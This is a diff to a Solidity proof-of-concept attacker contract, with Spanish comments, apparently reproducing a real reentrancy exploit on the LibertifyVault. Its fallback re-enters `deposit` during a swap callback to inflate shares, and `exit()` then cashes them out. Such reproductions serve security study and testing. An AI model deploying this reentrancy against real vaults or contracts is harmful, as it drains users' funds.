@@ -1,12 +1,11 @@
 // SPDX-License-Identifier: MIT
-pragma solidity ^0.8.26;
+pragma solidity 0.8.26;
 
 import {LibertifyVault} from "../../src/LibertifyVault.sol";
 
-/// El atacante se pone a sí mismo como ejecutor del swap. Hace uso de fallback para poder 
-/// hacer el reentrancy cuando el router llame a callBytes (podría haberse implementado esta función
-/// en vez de hacerlo así)
-
+/// El atacante se pone a sí mismo como ejecutor del swap. Como en el PoC real, no define
+/// `callBytes`: la llamada del router cae en `fallback()`. Desde ahí vuelve a entrar a
+/// `deposit` ANTES de devolver el resultado del swap de afuera.
 contract EjecutorMalicioso {
     LibertifyVault public immutable vault;
     uint256 private montoAdentro;
@@ -22,14 +21,18 @@ contract EjecutorMalicioso {
         vault.exit(); // cobra con las shares de más
     }
 
-     /// Para cobrar lo que paga `exit()`.
-    receive() external payable {}
-
-    /// La llamada del router cae acá cuando llama a callBytes
+    /// El router llama a `callBytes(...)` con los fondos del swap. Acá no existe: cae en el fallback.
     fallback() external payable {
-        if (yaEntro) return; // Queremos evitar entrar más de una vez -> por qué?
-        yaEntro = true;
-        vault.deposit{value: montoAdentro}(address(this)); 
+        if (!yaEntro) {
+            yaEntro = true;
+            vault.deposit{value: montoAdentro}(address(this)); // depósito de adentro
+        }
+        // Devuelve el resultado del swap (1:1) al router. En el de afuera, recién ahora:
+        // cuando el vault lea `totalSupply`, ya va a incluir las shares del de adentro.
+        (bool ok,) = msg.sender.call{value: msg.value}("");
+        require(ok);
     }
 
+    /// Para cobrar lo que paga `exit()` (ETH sin calldata).
+    receive() external payable {}
 }
